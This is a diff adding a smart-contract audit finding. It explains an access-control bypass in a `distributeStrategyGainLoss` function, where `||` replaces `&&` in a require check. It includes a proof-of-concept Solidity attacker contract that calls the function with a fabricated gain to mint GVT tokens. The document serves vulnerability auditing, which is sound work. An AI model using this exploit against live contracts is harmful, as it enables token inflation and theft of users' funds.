@@ -1,0 +1,26 @@
+1. Function `distributeStrategyGainLoss` (line 314-341) has the access control issue.
+   Reason: The `require` statement on line 316 uses a logical OR (`||`) instead of a logical AND (`&&`) to validate the caller's index. The condition `require(index > 0 || index <= N_COINS + 1, "!VaultAdaptor")` will always evaluate to true for any address. If an unauthorized address calls this function, `vaultIndexes[msg.sender]` defaults to `0`. The condition `0 > 0` is false, but `0 <= 4` (N_COINS + 1) is true, causing the require statement to pass. This allows any external address to bypass the access control, report arbitrary gains, and trigger the minting of GVT tokens to the reward address, leading to theft of funds or inflation of the token supply.
+
+**Proof of Concept:**
+An attacker can call the `distributeStrategyGainLoss` function directly. Since `vaultIndexes[msg.sender]` defaults to `0` for any address not explicitly set, the `require` check passes. The `index` then underflows to `2^256 - 1`, which causes the `else` branch to execute, treating the arbitrary gain amount as a Curve LP token gain and minting GVT tokens to the reward address.
+
+```solidity
+// Attacker contract
+contract Attacker {
+    IController public controller;
+
+    constructor(address _controller) public {
+        controller = IController(_controller);
+    }
+
+    function exploit(uint256 fakeGain) external {
+        // Call distributeStrategyGainLoss with arbitrary gain
+        // vaultIndexes[address(this)] defaults to 0
+        // require(0 > 0 || 0 <= 4) -> require(false || true) -> require(true)
+        // Access control bypassed
+        controller.distributeStrategyGainLoss(fakeGain, 0);
+        
+        // Result: GVT tokens are minted to the reward address based on the fakeGain
+    }
+}
+```
